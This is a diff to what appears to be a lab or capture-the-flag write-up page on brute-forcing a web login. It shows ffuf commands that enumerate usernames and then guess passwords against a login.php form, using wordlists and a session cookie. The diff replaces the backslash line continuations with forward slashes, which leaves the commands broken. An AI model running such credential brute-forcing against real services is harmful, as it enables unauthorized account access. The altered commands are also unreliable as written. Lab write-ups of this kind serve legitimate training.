@@ -1,4 +1,4 @@
----
+﻿---
 icon: key
 ---
 
@@ -22,13 +22,13 @@ grep -E '^[A-Za-z0-9]{12}$' /usr/share/wordlists/rockyou.txt | grep '[a-z]' | gr
 
 {% code overflow="wrap" %}
 ```python
-ffuf -w /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt \
--u "http://154.57.164.81:31665/login.php" \
--X POST \
--H "Content-Type: application/x-www-form-urlencoded" \
--b "PHPSESSID=4o61p4spv0v0gkt0nl9v6abe8r" \
--d "username=FUZZ&password=Abcdef123456&submit=submit" \
--mr "Invalid credentials" \
+ffuf -w /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt /
+-u "http://154.57.164.81:31665/login.php" /
+-X POST /
+-H "Content-Type: application/x-www-form-urlencoded" /
+-b "PHPSESSID=4o61p4spv0v0gkt0nl9v6abe8r" /
+-d "username=FUZZ&password=Abcdef123456&submit=submit" /
+-mr "Invalid credentials" /
 -t 50
 ```
 {% endcode %}
@@ -37,12 +37,12 @@ ffuf -w /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt \
 
 {% code overflow="wrap" %}
 ```bash
-ffuf -w rockyou_policy.txt -u "http://154.57.164.81:31665/login.php" \
--X POST \
--H "Content-Type: application/x-www-form-urlencoded" \
--b "PHPSESSID=4o61p4spv0v0gkt0nl9v6abe8r" \
--d "username=gladys&password=FUZZ&submit=submit" \
--fr "Invalid credentials" \
+ffuf -w rockyou_policy.txt -u "http://154.57.164.81:31665/login.php" /
+-X POST /
+-H "Content-Type: application/x-www-form-urlencoded" /
+-b "PHPSESSID=4o61p4spv0v0gkt0nl9v6abe8r" /
+-d "username=gladys&password=FUZZ&submit=submit" /
+-fr "Invalid credentials" /
 -t 50
 ```
 {% endcode %}
